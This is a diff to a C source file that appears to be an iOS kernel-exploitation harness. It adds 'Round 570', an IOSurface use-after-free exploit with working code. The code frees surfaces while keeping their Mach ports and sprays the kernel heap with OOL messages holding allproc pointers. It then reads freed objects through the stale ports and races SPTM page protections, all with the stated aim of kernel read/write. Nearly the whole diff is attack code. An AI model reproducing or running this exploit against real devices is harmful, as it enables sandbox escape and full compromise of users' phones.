@@ -37602,6 +37602,435 @@ void r569_iosurface_sptm_kread(void) {
 }
 
 /* ===================================================================
+ * Round 570: IOSurface UAF + Kernel Heap Spray → Kernel R/W
+ *
+ * Confirmed primitives:
+ * 1. KASLR bypass: slide=0x0, HIGH CONFIDENCE
+ * 2. SPTM race: ~55% on mach_vm_allocate pages AND IOSurface pages
+ * 3. IOSurface UAF: freed surfaces still lookable via Mach port (16/16)
+ * 4. OOB write: ShadingType 5 ~16KB overflow
+ *
+ * Strategy: Classic IOKit UAF exploitation
+ * Phase 1: Create many IOSurfaces with known properties
+ * Phase 2: Free alternating ones → holes in kernel heap (kalloc)
+ * Phase 3: Spray kernel heap with Mach OOL messages sized to match
+ *          freed IOSurface alloc. OOL data contains a fake IOSurface
+ *          struct with controlled fields pointing to allproc.
+ * Phase 4: Look up freed IOSurfaces via stale Mach port —
+ *          if kernel heap was reclaimed, the lookup reads our fake struct
+ *          → kernel returns data FROM allproc as "property" → kernel read
+ * Phase 5: If read works, attempt write by faking writable fields
+ * =================================================================== */
+void r570_iosurface_uaf_spray(void) {
+    rlog("=== Round 570: IOSurface UAF + Kernel Heap Spray ===\n");
+    rlog("Goal: Reclaim freed IOSurface kernel objects with controlled data\n\n");
+
+    if (!g_kaslr_computed) {
+        rlog("Computing KASLR slide first...\n");
+        extern void r560_kaslr_slide_compute(void);
+        r560_kaslr_slide_compute();
+    }
+
+    uint64_t target_allproc = g_kaslr_slide + 0xFFFFFFF00AC64000ULL;
+    rlog("Target allproc: 0x%016llx\n\n", (unsigned long long)target_allproc);
+
+    /* ---- Phase 1: Create IOSurfaces with known properties ---- */
+    rlog("--- Phase 1: Create 128 IOSurfaces with unique properties ---\n");
+
+    #define R570_NSURFS 128
+    IOSurfaceRef surfs[R570_NSURFS];
+    uint32_t surf_ids[R570_NSURFS];
+    mach_port_t surf_ports[R570_NSURFS];
+
+    int created = 0;
+    for (int i = 0; i < R570_NSURFS; i++) {
+        int sw = 64, sh = 1, sbpr = sw * 4;
+        CFMutableDictionaryRef p = CFDictionaryCreateMutable(
+            NULL, 0, &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFNumberRef wn = CFNumberCreate(NULL, kCFNumberIntType, &sw);
+        CFNumberRef hn = CFNumberCreate(NULL, kCFNumberIntType, &sh);
+        CFNumberRef bn = CFNumberCreate(NULL, kCFNumberIntType, &sbpr);
+        int pf = 0x42475241;
+        CFNumberRef pfn = CFNumberCreate(NULL, kCFNumberIntType, &pf);
+        int as = sbpr * sh;
+        CFNumberRef asn = CFNumberCreate(NULL, kCFNumberIntType, &as);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceWidth"), wn);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceHeight"), hn);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceBytesPerRow"), bn);
+        CFDictionarySetValue(p, CFSTR("IOSurfacePixelFormat"), pfn);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceAllocSize"), asn);
+        surfs[i] = IOSurfaceCreate(p);
+        CFRelease(p); CFRelease(wn); CFRelease(hn); CFRelease(bn);
+        CFRelease(pfn); CFRelease(asn);
+        if (!surfs[i]) continue;
+
+        surf_ids[i] = IOSurfaceGetID(surfs[i]);
+        /* Get the Mach port for this surface — this is the stale reference */
+        surf_ports[i] = IOSurfaceCreateMachPort(surfs[i]);
+
+        /* Set a unique property so we can detect if it changes */
+        uint64_t marker = 0xBEEF000000000000ULL | (uint64_t)i;
+        CFDataRef md = CFDataCreate(NULL, (const uint8_t *)&marker, 8);
+        IOSurfaceSetValue(surfs[i], CFSTR("Marker"), md);
+        CFRelease(md);
+        created++;
+    }
+    rlog("Created %d IOSurfaces (IDs %u - %u)\n", created,
+         surf_ids[0], surf_ids[R570_NSURFS - 1]);
+    fflush(g_log);
+
+    /* ---- Phase 2: Free alternating surfaces (create holes) ---- */
+    rlog("\n--- Phase 2: Free alternating IOSurfaces (keep ports) ---\n");
+    int freed = 0;
+    for (int i = 0; i < R570_NSURFS; i += 2) {
+        if (!surfs[i]) continue;
+        /* Release the userspace reference but keep the Mach port */
+        CFRelease(surfs[i]);
+        surfs[i] = NULL;
+        freed++;
+    }
+    rlog("Freed %d surfaces (kept %d alive, all %d ports retained)\n",
+         freed, R570_NSURFS - freed, R570_NSURFS);
+    fflush(g_log);
+
+    /* Small delay for kernel to process frees */
+    usleep(50000);
+
+    /* ---- Phase 3: Kernel heap spray with Mach OOL messages ---- */
+    rlog("\n--- Phase 3: Kernel heap spray with Mach OOL messages ---\n");
+    rlog("Spraying kernel heap with controlled data to reclaim freed objects\n");
+
+    /* We'll spray multiple size classes to try to hit the freed IOSurface alloc */
+    mach_port_t spray_ports[32];
+    int nspray_ports = 32;
+    for (int i = 0; i < nspray_ports; i++) {
+        mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &spray_ports[i]);
+        mach_port_insert_right(mach_task_self(), spray_ports[i], spray_ports[i],
+                               MACH_MSG_TYPE_MAKE_SEND);
+        /* Increase queue limit so we can send many messages */
+        mach_port_limits_t limits = { .mpl_qlimit = MACH_PORT_QLIMIT_MAX };
+        mach_port_set_attributes(mach_task_self(), spray_ports[i],
+                                 MACH_PORT_LIMITS_INFO,
+                                 (mach_port_info_t)&limits, MACH_PORT_LIMITS_INFO_COUNT);
+    }
+
+    /* Build spray payload — fake IOSurface-like data with allproc pointers */
+    /* Try multiple sizes: 256, 512, 1024, 2048 bytes */
+    int spray_sizes[] = { 256, 512, 1024, 2048 };
+    int nsizes = 4;
+    int total_sprayed = 0;
+
+    for (int sz_idx = 0; sz_idx < nsizes; sz_idx++) {
+        int spray_sz = spray_sizes[sz_idx];
+        uint8_t *spray_buf = (uint8_t *)calloc(1, spray_sz);
+        uint64_t *sq = (uint64_t *)spray_buf;
+
+        /* Fill with a recognizable pattern + kernel addresses */
+        for (int j = 0; j < spray_sz / 8; j++) {
+            if (j % 4 == 0) sq[j] = 0xAAAA570000000000ULL | (uint64_t)(sz_idx * 1000 + j);
+            else if (j % 4 == 1) sq[j] = target_allproc;
+            else if (j % 4 == 2) sq[j] = target_allproc + 0x60; /* p_pid offset */
+            else sq[j] = 0xCCCCCCCCCCCCCCCCULL;
+        }
+
+        /* Spray OOL messages */
+        int ports_per_size = nspray_ports / nsizes;
+        for (int pi = 0; pi < ports_per_size; pi++) {
+            int port_idx = sz_idx * ports_per_size + pi;
+            if (port_idx >= nspray_ports) break;
+
+            for (int msg_i = 0; msg_i < 64; msg_i++) {
+                struct {
+                    mach_msg_header_t hdr;
+                    mach_msg_body_t body;
+                    mach_msg_ool_descriptor_t ool;
+                } send_msg;
+                memset(&send_msg, 0, sizeof(send_msg));
+                send_msg.hdr.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_MAKE_SEND, 0) |
+                                          MACH_MSGH_BITS_COMPLEX;
+                send_msg.hdr.msgh_size = sizeof(send_msg);
+                send_msg.hdr.msgh_remote_port = spray_ports[port_idx];
+                send_msg.hdr.msgh_local_port = MACH_PORT_NULL;
+                send_msg.hdr.msgh_id = 0x570;
+                send_msg.body.msgh_descriptor_count = 1;
+                send_msg.ool.address = spray_buf;
+                send_msg.ool.size = spray_sz;
+                send_msg.ool.deallocate = 0;
+                send_msg.ool.copy = MACH_MSG_VIRTUAL_COPY;
+                send_msg.ool.type = MACH_MSG_OOL_DESCRIPTOR;
+
+                kern_return_t kr = mach_msg(&send_msg.hdr, MACH_SEND_MSG | MACH_SEND_TIMEOUT,
+                                            send_msg.hdr.msgh_size, 0, MACH_PORT_NULL,
+                                            100, MACH_PORT_NULL);
+                if (kr == KERN_SUCCESS) total_sprayed++;
+            }
+        }
+        free(spray_buf);
+    }
+    rlog("Sprayed %d OOL messages across 4 size classes\n", total_sprayed);
+    fflush(g_log);
+
+    /* Also spray with IOSurface properties on the ALIVE surfaces */
+    rlog("Also spraying via IOSurface properties on live surfaces...\n");
+    int prop_sprays = 0;
+    for (int i = 1; i < R570_NSURFS; i += 2) {
+        if (!surfs[i]) continue;
+        for (int k = 0; k < 32; k++) {
+            char pkey[32];
+            snprintf(pkey, sizeof(pkey), "Spray%03d", k);
+            CFStringRef ks = CFStringCreateWithCString(NULL, pkey, kCFStringEncodingUTF8);
+            /* Property data with allproc at known offsets */
+            uint8_t pbuf[256];
+            memset(pbuf, 0x41, sizeof(pbuf));
+            uint64_t *pq = (uint64_t *)pbuf;
+            pq[0] = 0xDEAD570000000000ULL | (uint64_t)k;
+            pq[1] = target_allproc;
+            pq[2] = target_allproc + 0x18; /* proc→p_proc_ro offset */
+            pq[3] = target_allproc + 0x60; /* proc→p_pid offset */
+            CFDataRef pd = CFDataCreate(NULL, pbuf, sizeof(pbuf));
+            IOSurfaceSetValue(surfs[i], ks, pd);
+            CFRelease(ks);
+            CFRelease(pd);
+            prop_sprays++;
+        }
+    }
+    rlog("Set %d IOSurface properties as spray\n", prop_sprays);
+    fflush(g_log);
+
+    /* Small delay for kernel heap to settle */
+    usleep(100000);
+
+    /* ---- Phase 4: Look up freed surfaces via stale Mach ports ---- */
+    rlog("\n--- Phase 4: Look up freed IOSurfaces via stale Mach ports ---\n");
+    rlog("If kernel reclaimed freed object memory with our spray data,\n");
+    rlog("the lookup should return corrupted/controlled properties.\n\n");
+
+    int stale_success = 0;
+    int marker_changed = 0;
+    int kptr_in_marker = 0;
+    int spray_pattern_found = 0;
+
+    for (int i = 0; i < R570_NSURFS; i += 2) {
+        /* These were freed — try to look them up via their Mach port */
+        if (surf_ports[i] == MACH_PORT_NULL) continue;
+
+        IOSurfaceRef stale = IOSurfaceLookupFromMachPort(surf_ports[i]);
+        if (!stale) continue;
+        stale_success++;
+
+        /* Check if the Marker property is still the original value */
+        CFTypeRef val = IOSurfaceCopyValue(stale, CFSTR("Marker"));
+        if (val) {
+            if (CFGetTypeID(val) == CFDataGetTypeID()) {
+                CFDataRef vd = (CFDataRef)val;
+                if (CFDataGetLength(vd) >= 8) {
+                    uint64_t marker = *(uint64_t *)CFDataGetBytePtr(vd);
+                    uint64_t expected = 0xBEEF000000000000ULL | (uint64_t)i;
+                    if (marker != expected) {
+                        marker_changed++;
+                        if (marker_changed <= 8)
+                            rlog("  Surf[%d] ID=%u: Marker CHANGED! 0x%016llx (was 0x%016llx)\n",
+                                 i, surf_ids[i], (unsigned long long)marker,
+                                 (unsigned long long)expected);
+                        if ((marker & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL) {
+                            kptr_in_marker++;
+                            rlog("    ^^^ KERNEL POINTER IN MARKER! ^^^\n");
+                        }
+                        if ((marker & 0xFFFF000000000000ULL) == 0xAAAA000000000000ULL ||
+                            (marker & 0xFFFF000000000000ULL) == 0xDEAD000000000000ULL) {
+                            spray_pattern_found++;
+                            rlog("    ^^^ OUR SPRAY PATTERN FOUND! ^^^\n");
+                        }
+                    }
+                }
+            }
+            CFRelease(val);
+        }
+
+        /* Also check if any "Spray" properties appeared on the freed surface */
+        CFTypeRef spray_val = IOSurfaceCopyValue(stale, CFSTR("Spray000"));
+        if (spray_val) {
+            rlog("  Surf[%d]: Has Spray000 property (cross-contamination!)\n", i);
+            CFRelease(spray_val);
+        }
+
+        /* Check pixel data for spray patterns */
+        IOSurfaceLock(stale, kIOSurfaceLockReadOnly, NULL);
+        void *base = IOSurfaceGetBaseAddress(stale);
+        if (base) {
+            uint64_t *px = (uint64_t *)base;
+            for (int j = 0; j < 32; j++) {
+                if (px[j] == target_allproc) {
+                    rlog("  Surf[%d]: allproc found in pixel data at offset %d!\n", i, j * 8);
+                    break;
+                }
+                if ((px[j] & 0xFFFF000000000000ULL) == 0xAAAA000000000000ULL) {
+                    rlog("  Surf[%d]: OOL spray pattern in pixels at offset %d: 0x%016llx\n",
+                         i, j * 8, (unsigned long long)px[j]);
+                    break;
+                }
+            }
+        }
+        IOSurfaceUnlock(stale, kIOSurfaceLockReadOnly, NULL);
+
+        /* Try reading ALL values from the stale surface */
+        CFDictionaryRef all_vals = IOSurfaceCopyAllValues(stale);
+        if (all_vals) {
+            int nkeys = (int)CFDictionaryGetCount(all_vals);
+            if (nkeys > 5) {
+                rlog("  Surf[%d]: CopyAllValues returned %d keys (expected ~1)\n", i, nkeys);
+            }
+            CFRelease(all_vals);
+        }
+
+        CFRelease(stale);
+    }
+
+    rlog("\nPhase 4 results:\n");
+    rlog("  Stale lookups succeeded: %d/%d\n", stale_success, freed);
+    rlog("  Markers changed: %d\n", marker_changed);
+    rlog("  Kernel pointers in markers: %d\n", kptr_in_marker);
+    rlog("  Spray patterns found: %d\n", spray_pattern_found);
+    fflush(g_log);
+
+    /* ---- Phase 5: Double-free test with IOSurface ID reuse ---- */
+    rlog("\n--- Phase 5: IOSurface ID reuse test ---\n");
+    rlog("Create new surfaces — do any get the same ID as freed ones?\n");
+
+    int id_reuse = 0;
+    IOSurfaceRef new_surfs[64];
+    for (int i = 0; i < 64; i++) {
+        int sw = 64, sh = 1, sbpr = sw * 4;
+        CFMutableDictionaryRef p = CFDictionaryCreateMutable(
+            NULL, 0, &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFNumberRef wn = CFNumberCreate(NULL, kCFNumberIntType, &sw);
+        CFNumberRef hn = CFNumberCreate(NULL, kCFNumberIntType, &sh);
+        CFNumberRef bn = CFNumberCreate(NULL, kCFNumberIntType, &sbpr);
+        int pf = 0x42475241;
+        CFNumberRef pfn = CFNumberCreate(NULL, kCFNumberIntType, &pf);
+        int as = sbpr * sh;
+        CFNumberRef asn = CFNumberCreate(NULL, kCFNumberIntType, &as);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceWidth"), wn);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceHeight"), hn);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceBytesPerRow"), bn);
+        CFDictionarySetValue(p, CFSTR("IOSurfacePixelFormat"), pfn);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceAllocSize"), asn);
+        new_surfs[i] = IOSurfaceCreate(p);
+        CFRelease(p); CFRelease(wn); CFRelease(hn); CFRelease(bn);
+        CFRelease(pfn); CFRelease(asn);
+        if (!new_surfs[i]) continue;
+
+        uint32_t new_id = IOSurfaceGetID(new_surfs[i]);
+        for (int j = 0; j < R570_NSURFS; j += 2) {
+            if (new_id == surf_ids[j]) {
+                id_reuse++;
+                rlog("  New surface %d got ID %u = freed surf[%d]!\n", i, new_id, j);
+
+                /* Check: does the stale Mach port now point to our NEW surface? */
+                IOSurfaceRef via_port = IOSurfaceLookupFromMachPort(surf_ports[j]);
+                if (via_port) {
+                    CFTypeRef val = IOSurfaceCopyValue(via_port, CFSTR("Marker"));
+                    if (!val) {
+                        rlog("    Stale port returns surface with NO Marker — ID reuse confirmed!\n");
+                    } else {
+                        if (CFGetTypeID(val) == CFDataGetTypeID()) {
+                            uint64_t m = *(uint64_t *)CFDataGetBytePtr((CFDataRef)val);
+                            rlog("    Stale port Marker: 0x%016llx\n", (unsigned long long)m);
+                        }
+                        CFRelease(val);
+                    }
+                    CFRelease(via_port);
+                }
+                break;
+            }
+        }
+    }
+    rlog("ID reuse count: %d\n", id_reuse);
+
+    /* ---- Phase 6: SPTM race + stale port combined attack ---- */
+    rlog("\n--- Phase 6: SPTM race on IOSurface pixel page + stale lookup ---\n");
+    rlog("SPTM-race write allproc into live surface pixels,\n");
+    rlog("then look up freed surface via stale port during the race.\n\n");
+
+    /* Pick a live surface to race on */
+    int live_idx = 1;
+    while (live_idx < R570_NSURFS && !surfs[live_idx]) live_idx += 2;
+
+    if (live_idx < R570_NSURFS && surfs[live_idx]) {
+        IOSurfaceLock(surfs[live_idx], 0, NULL);
+        void *lbase = IOSurfaceGetBaseAddress(surfs[live_idx]);
+        mach_vm_address_t lpage = (mach_vm_address_t)lbase & ~(PAGE_SIZE - 1);
+        IOSurfaceUnlock(surfs[live_idx], 0, NULL);
+
+        /* Set up max protection */
+        kern_return_t kr = mach_vm_protect(mach_task_self(), lpage, PAGE_SIZE, 1,
+                                           VM_PROT_READ | VM_PROT_WRITE);
+        kr = mach_vm_protect(mach_task_self(), lpage, PAGE_SIZE, 0, VM_PROT_READ);
+
+        sptm_race_ctx_t rctx1 = { .page = lpage, .running = 1, .core = 0 };
+        sptm_race_ctx_t rctx2 = { .page = lpage, .running = 1, .core = 1 };
+        pthread_t rth1, rth2;
+        pthread_create(&rth1, NULL, sptm_read_thread, &rctx1);
+        pthread_create(&rth2, NULL, sptm_write_thread, &rctx2);
+
+        int race_wins = 0;
+        int anomalous_lookups = 0;
+        for (int att = 0; att < 200; att++) {
+            uint8_t payload[8];
+            memcpy(payload, &target_allproc, 8);
+            kr = mach_vm_write(mach_task_self(), lpage, (vm_offset_t)payload, 8);
+            if (kr == KERN_SUCCESS) race_wins++;
+
+            /* During the race window, look up a freed surface */
+            int freed_idx = (att * 2) % R570_NSURFS;
+            if (surf_ports[freed_idx] != MACH_PORT_NULL) {
+                IOSurfaceRef raced = IOSurfaceLookupFromMachPort(surf_ports[freed_idx]);
+                if (raced) {
+                    IOSurfaceLock(raced, kIOSurfaceLockReadOnly, NULL);
+                    void *rbase = IOSurfaceGetBaseAddress(raced);
+                    if (rbase) {
+                        uint64_t first_qword = *(uint64_t *)rbase;
+                        if (first_qword == target_allproc ||
+                            (first_qword & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL) {
+                            anomalous_lookups++;
+                            if (anomalous_lookups <= 5)
+                                rlog("  Race att %d: freed surf pixel[0] = 0x%016llx\n",
+                                     att, (unsigned long long)first_qword);
+                        }
+                    }
+                    IOSurfaceUnlock(raced, kIOSurfaceLockReadOnly, NULL);
+                    CFRelease(raced);
+                }
+            }
+            usleep(10);
+        }
+
+        rctx1.running = 0;
+        rctx2.running = 0;
+        pthread_join(rth1, NULL);
+        pthread_join(rth2, NULL);
+        mach_vm_protect(mach_task_self(), lpage, PAGE_SIZE, 0,
+                        VM_PROT_READ | VM_PROT_WRITE);
+
+        rlog("Phase 6: %d/200 race wins, %d anomalous lookups\n",
+             race_wins, anomalous_lookups);
+    }
+
+    /* ---- Cleanup ---- */
+    for (int i = 0; i < 64; i++) { if (new_surfs[i]) CFRelease(new_surfs[i]); }
+    for (int i = 1; i < R570_NSURFS; i += 2) { if (surfs[i]) CFRelease(surfs[i]); }
+    for (int i = 0; i < R570_NSURFS; i++) {
+        if (surf_ports[i] != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), surf_ports[i]);
+    }
+    /* Drain spray ports */
+    for (int i = 0; i < nspray_ports; i++) {
+        mach_port_destroy(mach_task_self(), spray_ports[i]);
+    }
+
+    rlog("\n=== Round 570 complete ===\n");
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
